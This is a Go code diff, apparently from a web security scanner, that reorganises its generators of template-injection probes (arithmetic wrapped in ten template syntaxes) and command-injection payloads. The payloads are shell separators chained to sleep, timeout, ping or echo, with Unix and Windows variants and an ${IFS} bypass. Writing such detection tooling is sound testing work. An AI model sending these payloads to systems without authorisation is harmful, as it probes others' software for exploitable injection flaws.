@@ -23,41 +23,64 @@ func number(minimum int) int {
 	return minimum + value%minimum
 }
 
-type Template struct {
-	Expression string
-	Product    string
-	Literal    string
+type Arithmetic struct {
+	Literal string
+	Product string
 }
 
-func Templates() []Template {
+func Compute() Arithmetic {
 	left := number(997)
 	right := number(443)
-	product := strconv.Itoa(left * right)
-	literal := strconv.Itoa(left) + "*" + strconv.Itoa(right)
-	wrappers := []string{
-		"{{" + literal + "}}",
-		"${" + literal + "}",
-		"${{" + literal + "}}",
-		"#{" + literal + "}",
-		"<%= " + literal + " %>",
-		"{" + literal + "}",
-		"*{" + literal + "}",
-		"@(" + literal + ")",
-		"~{" + literal + "}",
-		"#set($seed=" + literal + ")$seed",
+	return Arithmetic{
+		Literal: strconv.Itoa(left) + "*" + strconv.Itoa(right),
+		Product: strconv.Itoa(left * right),
 	}
-	var out []Template
-	for _, wrapper := range wrappers {
-		out = append(out, Template{Expression: wrapper, Product: product, Literal: literal})
-	}
-	return out
 }
 
-func Times(seconds int) []string {
+func Syntaxes() []string {
+	return []string{
+		"{{EXPR}}",
+		"${EXPR}",
+		"${{EXPR}}",
+		"#{EXPR}",
+		"<%= EXPR %>",
+		"{EXPR}",
+		"*{EXPR}",
+		"@(EXPR)",
+		"~{EXPR}",
+		"#set($seed=EXPR)$seed",
+	}
+}
+
+func Wrap(syntax, expression string) string {
+	return replace(syntax, "EXPR", expression)
+}
+
+func replace(template, token, value string) string {
+	out := make([]byte, 0, len(template)+len(value))
+	for index := 0; index < len(template); {
+		if index+len(token) <= len(template) && template[index:index+len(token)] == token {
+			out = append(out, value...)
+			index += len(token)
+			continue
+		}
+		out = append(out, template[index])
+		index++
+	}
+	return string(out)
+}
+
+type Timed struct {
+	Payload string
+	System  string
+}
+
+func Times(seconds int) []Timed {
 	delay := strconv.Itoa(seconds)
 	sleep := "sleep " + delay
+	timeout := "timeout /t " + delay
 	ping := "ping -n " + delay + " 127.0.0.1"
-	return []string{
+	unix := []string{
 		";" + sleep,
 		"; " + sleep + " ;",
 		"|" + sleep,
@@ -68,13 +91,26 @@ func Times(seconds int) []string {
 		"`" + sleep + "`",
 		"';" + sleep + ";'",
 		"\";" + sleep + ";\"",
-		"&" + ping + "&",
-		"|" + ping,
 	}
+	windows := []string{
+		"&" + timeout,
+		"&&" + timeout,
+		"|" + ping,
+		"&" + ping + "&",
+	}
+	var out []Timed
+	for _, payload := range unix {
+		out = append(out, Timed{Payload: payload, System: "unix"})
+	}
+	for _, payload := range windows {
+		out = append(out, Timed{Payload: payload, System: "windows"})
+	}
+	return out
 }
 
 func Echoes(marker string) []string {
 	show := "echo " + marker
+	space := "echo${IFS}" + marker
 	return []string{
 		";" + show,
 		"|" + show,
@@ -84,5 +120,7 @@ func Echoes(marker string) []string {
 		"';" + show + ";'",
 		"\";" + show + ";\"",
 		"\n" + show + "\n",
+		";" + space,
+		"&" + show,
 	}
 }
